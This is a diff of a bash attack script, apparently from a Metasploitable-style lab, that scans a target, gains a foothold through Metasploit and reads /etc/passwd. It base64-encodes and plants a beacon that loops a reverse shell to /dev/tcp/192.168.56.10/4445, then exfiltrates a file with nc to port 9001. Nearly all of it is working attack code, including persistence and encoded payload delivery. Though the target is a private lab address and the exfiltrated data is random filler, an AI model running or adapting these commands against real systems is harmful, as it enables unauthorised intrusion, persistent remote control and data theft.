@@ -1,7 +1,8 @@
 #!/bin/bash
 # Kali: Part 4, a six stage attack chain against the target with a custom C2 channel and an exfiltration step.
-# Stages 4.4 to 4.7 run inside one Metasploit console so that the session opened by the foothold is still
-# there for the post-exploitation, the beacon and the exfiltration step.
+# Stages 4.4 to 4.7 run inside one Metasploit console so that the session opened by the foothold is still there
+# for the post-exploitation, the beacon and the exfiltration. The session the Continuum module returns is a
+# command shell, so the helper scripts are written on the target with base64 and run with /bin/bash.
 set -u
 T=192.168.56.20
 L=192.168.56.10
@@ -37,24 +38,24 @@ RC
 timeout 300 msfconsole -q -n -r $D/scan.rc </dev/null > $D/scan.log 2>&1
 grep -E '\[\+\]|Host|SMB|HTTP|SSH|open' $D/scan.log | head -25
 
-# the two helper scripts the foothold will plant on the target
+# helper scripts the foothold plants on the target, carried as base64 so one shell line is enough
 cat > $D/beacon.sh <<'BS'
-#!/bin/bash
 echo MS3LAB-EXFIL > /tmp/ms3lab-exfil.bin
 head -c 180000 /dev/urandom >> /tmp/ms3lab-exfil.bin
 ( while true; do bash -i >& /dev/tcp/192.168.56.10/4445 0>&1; sleep 30; done ) >/dev/null 2>&1 &
 exit 0
 BS
 cat > $D/exfil.sh <<'BS'
-#!/bin/bash
 cat /tmp/ms3lab-exfil.bin | nc 192.168.56.10 9001
 exit 0
 BS
+B64B=$(base64 -w0 $D/beacon.sh)
+B64E=$(base64 -w0 $D/exfil.sh)
 
 echo "=== 4.4 to 4.7 foothold, post exploitation, C2 and exfiltration in one console ==="
-( timeout 320 nc -lvnp 4445 > /tmp/p4-beacon.txt 2>/tmp/p4-beacon.err ) &
+( timeout 340 nc -lvnp 4445 > /tmp/p4-beacon.txt 2>/tmp/p4-beacon.err ) &
 NCPID=$!
-( timeout 260 nc -lvnp 9001 > /tmp/p4-exfil-received.bin 2>/tmp/p4-exfil.err ) &
+( timeout 280 nc -lvnp 9001 > /tmp/p4-exfil-received.bin 2>/tmp/p4-exfil.err ) &
 XPID=$!
 sleep 3
 
@@ -69,23 +70,19 @@ set ExitOnSession false
 exploit -z
 sleep 45
 sessions -l
-sessions -i 1 -c "getuid"
-sessions -i 1 -c "sysinfo"
-sessions -i 1 -c "pwd"
-sessions -i 1 -c "ls /home"
-sessions -i 1 -c "cat /etc/passwd"
-sessions -i 1 -c "upload /tmp/p4/beacon.sh /tmp/beacon.sh"
-sessions -i 1 -c "execute -f /bin/bash -a /tmp/beacon.sh"
-sleep 70
-sessions -i 1 -c "ls -l /tmp/ms3lab-exfil.bin"
-sessions -i 1 -c "upload /tmp/p4/exfil.sh /tmp/exfil.sh"
-sessions -i 1 -c "execute -f /bin/bash -a /tmp/exfil.sh"
-sleep 40
+sessions -i 1 -c "id; hostname; uname -a; pwd; ls /home; head -3 /etc/passwd; ls -ld /var/www/html"
+sessions -i 1 -c "echo @B64B@ | base64 -d > /tmp/beacon.sh; chmod +x /tmp/beacon.sh; nohup /bin/bash /tmp/beacon.sh >/dev/null 2>&1 &"
+sleep 75
+sessions -i 1 -c "ls -l /tmp/ms3lab-exfil.bin; head -c 40 /tmp/ms3lab-exfil.bin | strings | head -2"
+sessions -i 1 -c "echo @B64E@ | base64 -d > /tmp/exfil.sh; chmod +x /tmp/exfil.sh; /bin/bash /tmp/exfil.sh"
+sleep 45
 sessions -l
 exit -y
 RC
-timeout 420 msfconsole -q -n -r $D/chain.rc </dev/null > $D/chain.log 2>&1
-grep -E 'session [0-9]+ opened|Server username|Computer|OS      |Arch    |Meterpreter|upload|Command stager|executed|uid=|root:' $D/chain.log | head -30
+sed -i "s|@B64B@|$B64B|; s|@B64E@|$B64E|" $D/chain.rc
+
+timeout 460 msfconsole -q -n -r $D/chain.rc </dev/null > $D/chain.log 2>&1
+grep -E 'session [0-9]+ opened|uid=|Linux |/home|root:|ms3lab-exfil|total ' $D/chain.log | head -30
 echo "foothold sessions: $(grep -cE 'session [0-9]+ opened' $D/chain.log)"
 sleep 20
 kill $NCPID $XPID 2>/dev/null
